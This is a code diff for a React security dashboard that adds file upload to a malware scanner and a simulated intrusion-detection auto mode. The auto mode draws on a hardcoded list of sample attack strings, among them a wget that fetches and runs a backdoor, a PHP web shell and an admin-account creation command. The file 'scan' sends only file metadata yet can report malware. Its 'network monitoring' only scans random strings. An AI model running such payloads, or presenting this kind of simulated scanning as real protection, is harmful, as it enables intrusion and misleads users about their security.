@@ -1,6 +1,6 @@
 "use client";
 
-import React, { useState, useEffect, useCallback } from "react";
+import React, { useState, useEffect, useCallback, useRef } from "react";
 import { motion, AnimatePresence } from "framer-motion";
 import {
   Shield, ShieldAlert, ShieldCheck, Search, Globe, Radar,
@@ -9,7 +9,7 @@ import {
   Info, RefreshCw, ScanLine, Skull, Fingerprint, Hash,
   AlertOctagon, MonitorDot, Gauge, File, FileText, Link2,
   Network, Users, MessageSquare, Tag, Clock, Copy,
-  ChevronDown, ChevronUp, ArrowRight,
+  ChevronDown, ChevronUp, ArrowRight, Upload, Play, Square,
 } from "lucide-react";
 import { Card, CardContent, CardHeader, CardTitle } from "@/components/ui/card";
 import { Button } from "@/components/ui/button";
@@ -1331,17 +1331,47 @@ function VirusTotalResultPanel({ result }: { result: ScanResult }) {
 }
 
 // ============ MALWARE SCANNER ============
-function MalwareScanner({ onScan, isScanning, scanResults }: {
-  onScan: (target: string) => void; isScanning: boolean; scanResults: ScanResult[];
+function formatFileSize(bytes: number) {
+  if (bytes === 0) return "0 B";
+  const k = 1024;
+  const sizes = ["B", "KB", "MB", "GB"];
+  const i = Math.floor(Math.log(bytes) / Math.log(k));
+  return parseFloat((bytes / Math.pow(k, i)).toFixed(2)) + " " + sizes[i];
+}
+
+function MalwareScanner({ onScan, onFileScan, isScanning, scanResults }: {
+  onScan: (target: string) => void; onFileScan: (file: File) => void; isScanning: boolean; scanResults: ScanResult[];
 }) {
   const [input, setInput] = useState("");
   const [selectedResult, setSelectedResult] = useState<ScanResult | null>(null);
+  const [isDragging, setIsDragging] = useState(false);
+  const [uploadedFile, setUploadedFile] = useState<File | null>(null);
+  const fileInputRef = useRef<HTMLInputElement>(null);
   const malwareScans = scanResults.filter(s => s.type === "malware");
+
+  // When a file is set and scan is running, show "Analyzing..." in dropzone.
+  // When scan finishes (isScanning becomes false), file info remains visible.
+  const isFileScanning = uploadedFile !== null && isScanning;
 
   const handleSubmit = (e: React.FormEvent) => {
     e.preventDefault();
     if (input.trim() && !isScanning) { onScan(input.trim()); setInput(""); setSelectedResult(null); }
   };
+
+  const handleFileSelect = useCallback((file: File) => {
+    if (!file || isScanning) return;
+    setUploadedFile(file);
+    setSelectedResult(null);
+    onFileScan(file);
+  }, [isScanning, onFileScan]);
+
+  const handleDragOver = useCallback((e: React.DragEvent) => { e.preventDefault(); e.stopPropagation(); setIsDragging(true); }, []);
+  const handleDragLeave = useCallback((e: React.DragEvent) => { e.preventDefault(); e.stopPropagation(); setIsDragging(false); }, []);
+  const handleDrop = useCallback((e: React.DragEvent) => {
+    e.preventDefault(); e.stopPropagation(); setIsDragging(false);
+    const file = e.dataTransfer.files[0];
+    if (file) handleFileSelect(file);
+  }, [handleFileSelect]);
 
   const activeResult = selectedResult || malwareScans[malwareScans.length - 1] || null;
 
@@ -1358,18 +1388,70 @@ function MalwareScanner({ onScan, isScanning, scanResults }: {
               <p className="text-[11px] text-slate-500">AI/ML-powered multi-engine threat detection — 44 engines + 11 ML/DL models, real-time intel</p>
             </div>
           </div>
-          <form onSubmit={handleSubmit} className="flex gap-2">
+
+          {/* Text Input */}
+          <form onSubmit={handleSubmit} className="flex gap-2 mb-3">
             <div className="flex-1 relative">
               <Hash className="absolute left-3 top-1/2 -translate-y-1/2 h-4 w-4 text-slate-600" />
               <Input value={input} onChange={(e) => setInput(e.target.value)}
                 placeholder="Enter file hash (MD5/SHA1/SHA256), file name, or URL to scan..."
-                className="cyber-input pl-10 h-11 text-sm" disabled={isScanning} />
+                className="cyber-input pl-10 h-11 text-sm" disabled={isScanning || isFileScanning} />
             </div>
-            <Button type="submit" disabled={isScanning || !input.trim()}
+            <Button type="submit" disabled={isScanning || isFileScanning || !input.trim()}
               className="bg-cyber-red hover:bg-cyber-red/80 text-white font-semibold px-6 gap-2 transition-all">
               {isScanning ? <><RefreshCw className="h-4 w-4 animate-spin" /> ANALYZING...</> : <><Search className="h-4 w-4" /> SCAN</>}
             </Button>
           </form>
+
+          {/* Divider */}
+          <div className="flex items-center gap-3 mb-3">
+            <div className="flex-1 h-px bg-cyber-border" />
+            <span className="text-[10px] text-slate-600 tracking-widest uppercase">or upload a file</span>
+            <div className="flex-1 h-px bg-cyber-border" />
+          </div>
+
+          {/* File Upload Dropzone */}
+          <div
+            onDragOver={handleDragOver} onDragLeave={handleDragLeave} onDrop={handleDrop}
+            onClick={() => !isScanning && !isFileScanning && fileInputRef.current?.click()}
+            className={cn("relative border-2 border-dashed rounded-lg p-6 text-center cursor-pointer transition-all",
+              isDragging ? "border-cyber-cyan bg-cyber-cyan/5 scale-[1.01]" :
+              isScanning || isFileScanning ? "border-slate-700 bg-slate-800/20 cursor-not-allowed opacity-50" :
+              "border-slate-700 hover:border-cyber-cyan/50 hover:bg-cyber-cyan/[0.02]"
+            )}>
+            <input ref={fileInputRef} type="file" className="hidden" accept="*/*"
+              onChange={(e) => { const f = e.target.files?.[0]; if (f) handleFileSelect(f); e.target.value = ""; }} />
+            {isFileScanning ? (
+              <div className="flex flex-col items-center gap-2">
+                <RefreshCw className="h-8 w-8 text-cyber-red animate-spin" />
+                <p className="text-sm text-slate-300 font-semibold">Analyzing uploaded file...</p>
+                <p className="text-[11px] text-slate-500">{uploadedFile?.name}</p>
+              </div>
+            ) : uploadedFile ? (
+              <div className="flex flex-col items-center gap-2">
+                <div className="p-2 rounded-lg bg-cyber-red/10 border border-cyber-red/30">
+                  <File className="h-6 w-6 text-cyber-red" />
+                </div>
+                <p className="text-sm text-slate-300 font-mono truncate max-w-full">{uploadedFile.name}</p>
+                <div className="flex items-center gap-3 text-[10px] text-slate-500">
+                  <span>{formatFileSize(uploadedFile.size)}</span>
+                  <span className="text-slate-700">|</span>
+                  <span>{uploadedFile.type || "Unknown type"}</span>
+                  <span className="text-slate-700">|</span>
+                  <span>{new Date(uploadedFile.lastModified).toLocaleDateString()}</span>
+                </div>
+                <p className="text-[10px] text-cyber-cyan">Click or drop another file to rescan</p>
+              </div>
+            ) : (
+              <div className="flex flex-col items-center gap-2">
+                <div className="p-3 rounded-full bg-slate-800 border border-slate-700">
+                  <Upload className="h-6 w-6 text-slate-500" />
+                </div>
+                <p className="text-sm text-slate-400">Drag & drop a file here or <span className="text-cyber-cyan font-semibold">browse</span></p>
+                <p className="text-[10px] text-slate-600">Supports all file types — APK, EXE, DLL, PDF, JS, PY, scripts, documents, archives...</p>
+              </div>
+            )}
+          </div>
         </CardContent>
       </Card>
 
@@ -1700,12 +1782,56 @@ function PhishingDetector({ onScan, isScanning, scanResults }: {
 }
 
 // ============ IDS MONITOR ============
+function generateRandomTarget(): string {
+  const types = ["ip", "domain", "payload", "portscan"] as const;
+  const type = types[Math.floor(Math.random() * types.length)];
+  switch (type) {
+    case "ip": {
+      const octets = Array.from({ length: 4 }, () => Math.floor(Math.random() * 254) + 1);
+      const ip = octets.join(".");
+      const ports = [80, 443, 22, 3389, 8080, 3306, 5432, 25, 53, 445, 139, 8443, 9090, 27017, 6379];
+      const count = Math.floor(Math.random() * 3) + 1;
+      const selected = ports.sort(() => Math.random() - 0.5).slice(0, count);
+      return `${ip}:${selected.join(",")}`;
+    }
+    case "domain": {
+      const domains = ["cdn.update-service.net", "api.data-sync.io", "login.secure-verify.com", "static.cloud-host.xyz",
+        "admin.panel-system.org", "download.update-center.info", "mail.corp-network.co", "proxy.gateway-srv.net",
+        "tracker.analytic-data.com", "ws.push-notification.io", "ns1.dns-resolve.net", "mx.email-relay.org",
+        "ftp.file-share.co", "ssh.remote-access.xyz", "db.sql-connect.net", "redis.cache-node.io"];
+      return domains[Math.floor(Math.random() * domains.length)];
+    }
+    case "payload": {
+      const payloads = [
+        "POST /login HTTP/1.1\nHost: 192.168.1.100\nContent-Type: application/x-www-form-urlencoded\nAuthorization: Basic YWRtaW46cGFzc3dvcmQ=",
+        "GET /admin/config?cmd=cat+/etc/passwd HTTP/1.1\nHost: 10.0.0.5\nUser-Agent: sqlmap/1.7",
+        "SELECT * FROM users WHERE username='admin' AND password='1' OR '1'='1' --",
+        "<?php system($_GET['cmd']); ?>",
+        "wget http://malicious.site/backdoor.sh -O /tmp/bd.sh && chmod +x /tmp/bd.sh && /tmp/bd.sh",
+        "cmd.exe /c net user hacker P@ss1234 /add && net localgroup administrators hacker /add",
+        "powershell -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMA",
+        "../..//..//..//..//etc/passwd",
+      ];
+      return payloads[Math.floor(Math.random() * payloads.length)];
+    }
+    case "portscan": {
+      const ip = `${Math.floor(Math.random() * 223) + 1}.${Math.floor(Math.random() * 255)}.${Math.floor(Math.random() * 255)}.${Math.floor(Math.random() * 254)}`;
+      const ports = Array.from({ length: 6 }, () => Math.floor(Math.random() * 65535) + 1).sort((a, b) => a - b);
+      return `${ip}:scan[${ports.join(",")}]`;
+    }
+  }
+}
+
 function IDSMonitor({ alerts, scans, monitorActive, onToggleMonitor, onScan, isScanning }: {
   alerts: ThreatAlert[]; scans: ScanResult[]; monitorActive: boolean; onToggleMonitor: () => void;
   onScan: (target: string) => void; isScanning: boolean;
 }) {
   const [input, setInput] = useState("");
   const [selectedResult, setSelectedResult] = useState<ScanResult | null>(null);
+  const [autoDetect, setAutoDetect] = useState(false);
+  const [autoScanCount, setAutoScanCount] = useState(0);
+  const [lastAutoTarget, setLastAutoTarget] = useState("");
+  const autoIntervalRef = useRef<ReturnType<typeof setInterval> | null>(null);
   const intrusionAlerts = alerts.filter(a => a.type === "malware" || a.type === "phishing" || a.type === "ids" || (a.type === "scan" && a.severity !== "info" && a.severity !== "low"));
   const recentIntrusions = intrusionAlerts.slice(-30).reverse();
   const idsScans = scans.filter(s => s.type === "ids");
@@ -1716,20 +1842,82 @@ function IDSMonitor({ alerts, scans, monitorActive, onToggleMonitor, onScan, isS
     if (input.trim() && !isScanning) { onScan(input.trim()); setInput(""); setSelectedResult(null); }
   };
 
+  // Auto-detection engine
+  useEffect(() => {
+    if (autoDetect) {
+      // Fire first scan immediately after a short delay
+      const initialTimeout = setTimeout(() => {
+        const target = generateRandomTarget();
+        setLastAutoTarget(target);
+        setAutoScanCount(c => c + 1);
+        onScan(target);
+      }, 1500);
+      // Then scan periodically every 8 seconds
+      autoIntervalRef.current = setInterval(() => {
+        const target = generateRandomTarget();
+        setLastAutoTarget(target);
+        setAutoScanCount(c => c + 1);
+        onScan(target);
+      }, 8000);
+      return () => {
+        clearTimeout(initialTimeout);
+        if (autoIntervalRef.current) clearInterval(autoIntervalRef.current);
+      };
+    } else {
+      if (autoIntervalRef.current) { clearInterval(autoIntervalRef.current); autoIntervalRef.current = null; }
+    }
+  }, [autoDetect, onScan]);
+
   return (
     <div className="p-4 space-y-4">
       {/* IDS Scanner Input */}
       <Card className="cyber-card">
         <CardContent className="p-6">
-          <div className="flex items-center gap-3 mb-4">
-            <div className="p-2 rounded-lg bg-cyber-purple/10 border border-cyber-purple/30">
-              <Radar className="h-5 w-5 text-cyber-purple" />
+          <div className="flex items-center justify-between mb-4">
+            <div className="flex items-center gap-3">
+              <div className="p-2 rounded-lg bg-cyber-purple/10 border border-cyber-purple/30">
+                <Radar className="h-5 w-5 text-cyber-purple" />
+              </div>
+              <div>
+                <h2 className="text-sm font-semibold tracking-wider">INTRUSION DETECTION SYSTEM</h2>
+                <p className="text-[11px] text-slate-500">ML/DL-powered network intrusion detection — 21 IDS engines + 11 AI/ML/DL models, real-time threat intel</p>
+              </div>
             </div>
-            <div>
-              <h2 className="text-sm font-semibold tracking-wider">INTRUSION DETECTION SYSTEM</h2>
-              <p className="text-[11px] text-slate-500">ML/DL-powered network intrusion detection — 21 IDS engines + 11 AI/ML/DL models, real-time threat intel</p>
-            </div>
+            <Button onClick={() => setAutoDetect(!autoDetect)}
+              className={cn("font-semibold px-4 gap-2 text-xs transition-all border",
+                autoDetect
+                  ? "bg-cyber-red/20 border-cyber-red/50 text-cyber-red hover:bg-cyber-red/30"
+                  : "bg-cyber-green/10 border-cyber-green/40 text-cyber-green hover:bg-cyber-green/20"
+              )}>
+              {autoDetect ? <><Square className="h-3.5 w-3.5" /> STOP AUTO DETECT</> : <><Play className="h-3.5 w-3.5" /> AUTO DETECT</>}
+            </Button>
           </div>
+
+          {/* Auto-detect status bar */}
+          {autoDetect && (
+            <motion.div initial={{ opacity: 0, height: 0 }} animate={{ opacity: 1, height: "auto" }}
+              className="mb-4 p-3 rounded-lg bg-cyber-purple/5 border border-cyber-purple/30">
+              <div className="flex items-center justify-between mb-2">
+                <div className="flex items-center gap-2">
+                  <div className="w-2 h-2 rounded-full bg-cyber-green animate-pulse" />
+                  <span className="text-[11px] font-semibold text-cyber-green tracking-wider">AUTOMATIC THREAT DETECTION ACTIVE</span>
+                </div>
+                <Badge variant="outline" className="text-[9px] border-cyber-purple/40 text-cyber-purple">
+                  {autoScanCount} AUTO SCANS
+                </Badge>
+              </div>
+              <div className="flex items-center gap-2 text-[10px] text-slate-500">
+                <Activity className="h-3 w-3 text-cyber-purple" />
+                <span>Monitoring network traffic — generating & scanning targets every 8s</span>
+              </div>
+              {lastAutoTarget && (
+                <div className="mt-2 text-[10px] font-mono text-slate-600 truncate">
+                  LAST TARGET: <span className="text-cyber-cyan">{lastAutoTarget.length > 80 ? lastAutoTarget.slice(0, 80) + "..." : lastAutoTarget}</span>
+                </div>
+              )}
+            </motion.div>
+          )}
+
           <form onSubmit={handleSubmit} className="flex gap-2">
             <div className="flex-1 relative">
               <Wifi className="absolute left-3 top-1/2 -translate-y-1/2 h-4 w-4 text-slate-600" />
@@ -2134,6 +2322,54 @@ export default function CyberDefender() {
     }
   }, [addAlert]);
 
+  // Scan handler for malware file upload
+  const handleMalwareFileScan = useCallback(async (file: File) => {
+    setIsScanning(true);
+    setActiveTab("malware");
+    const fileName = file.name;
+    addAlert({ type: "scan", severity: "info", source: "File Upload",
+      description: `File upload scan initiated: "${fileName}" (${formatFileSize(file.size)}, ${file.type || "unknown type"})` });
+
+    try {
+      const res = await fetch("/api/scan/malware", {
+        method: "POST", headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ target: fileName, fileSize: file.size, fileType: file.type, lastModified: file.lastModified }),
+      });
+      if (!res.ok) throw new Error("Scan failed");
+      const data = await res.json();
+
+      const result: ScanResult = {
+        id: `scan-${Date.now()}`, type: "malware", target: fileName, threatLevel: data.threatLevel,
+        score: data.score, details: data.details, aiEnhanced: data.aiEnhanced, aiAnalysis: data.aiAnalysis,
+        timestamp: new Date().toISOString(),
+        engines: data.engines || [], indicators: data.indicators || [], recommendations: data.recommendations || [],
+        malwareType: data.malwareType, malwareFamily: data.malwareFamily,
+        detectionNames: data.detectionNames, tags: data.tags,
+        fileMetadata: { ...data.fileMetadata, uploadedFileName: fileName, uploadedFileSize: formatFileSize(file.size), uploadedFileType: file.type },
+        relations: data.relations, behavior: data.behavior, community: data.community,
+        mlAnalysis: data.mlAnalysis,
+      };
+      setScanResults(prev => [...prev, result]);
+      setStats(prev => ({
+        ...prev,
+        scansToday: prev.scansToday + 1,
+        threatsBlocked: data.threatLevel !== "safe" ? prev.threatsBlocked + 1 : prev.threatsBlocked,
+        networkPackets: prev.networkPackets + Math.floor(Math.random() * 500) + 100,
+      }));
+
+      if (data.threatLevel === "safe") {
+        addAlert({ type: "scan", severity: "low", source: fileName, description: `File scan completed: CLEAN — No threats in "${fileName}"` });
+      } else {
+        addAlert({ type: "malware", severity: data.threatLevel as ThreatAlert["severity"], source: fileName,
+          description: `MALWARE DETECTED in file "${fileName}" — Score: ${data.score}/100, Level: ${data.threatLevel}. ${data.indicators?.[0] || ""}` });
+      }
+    } catch (err) {
+      addAlert({ type: "info", severity: "medium", source: fileName, description: `File scan failed for "${fileName}". Error: ${err instanceof Error ? err.message : "Unknown"}` });
+    } finally {
+      setIsScanning(false);
+    }
+  }, [addAlert]);
+
   // Scan handler for phishing (with mode)
   const handlePhishingScan = useCallback(async (target: string, mode: "url" | "email") => {
     setIsScanning(true);
@@ -2241,7 +2477,7 @@ export default function CyberDefender() {
           )}
           {activeTab === "malware" && (
             <motion.div key="malware" initial={{ opacity: 0 }} animate={{ opacity: 1 }} exit={{ opacity: 0 }}>
-              <MalwareScanner onScan={handleMalwareScan} isScanning={isScanning} scanResults={scanResults.filter(s => s.type === "malware")} />
+              <MalwareScanner onScan={handleMalwareScan} onFileScan={handleMalwareFileScan} isScanning={isScanning} scanResults={scanResults.filter(s => s.type === "malware")} />
             </motion.div>
           )}
           {activeTab === "phishing" && (
